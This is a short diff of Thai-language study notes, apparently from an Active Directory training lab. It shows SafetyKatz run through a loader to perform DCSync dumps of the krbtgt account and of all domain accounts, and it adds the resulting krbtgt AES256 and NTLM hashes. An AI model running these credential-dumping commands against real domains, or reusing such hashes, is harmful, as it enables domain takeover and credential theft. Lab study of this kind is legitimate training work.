@@ -64,15 +64,18 @@ Dump แค่ krbtgt
 C:\AD\Tools\Loader.exe -path C:\AD\Tools\SafetyKatz.exe -args "lsadump::evasive-dcsync /domain:dollarcorp.moneycorp.local /dc:dcorp-dc.dollarcorp.moneycorp.local /user:dcorp\krbtgt" "exit"
 ```
 
+```powershell
+krbtgt AES256: 154cb6624b1d859f7080a6615adc488f09f92843879b3d914cbcb5a8c3cda848
+krbtgt NTLM: 4e9815869d2090ccfca61c1fe0d23986
+```
+
 Dump ทั้งหมดเลย
 ```powershell
 C:\AD\Tools\Loader.exe -path C:\AD\Tools\SafetyKatz.exe -args "lsadump::evasive-dcsync /domain:dollarcorp.moneycorp.local /dc:dcorp-dc.dollarcorp.moneycorp.local /all /csv" "exit"
 ```
 ![[Pasted image 20260824230621.png]]
 
-```powe
-154cb6624b1d859f7080a6615adc488f09f92843879b3d914cbcb5a8c3cda848 #AES256
-```
+
 
 เป็นที่มาของ [[Flag 11-17]]
 
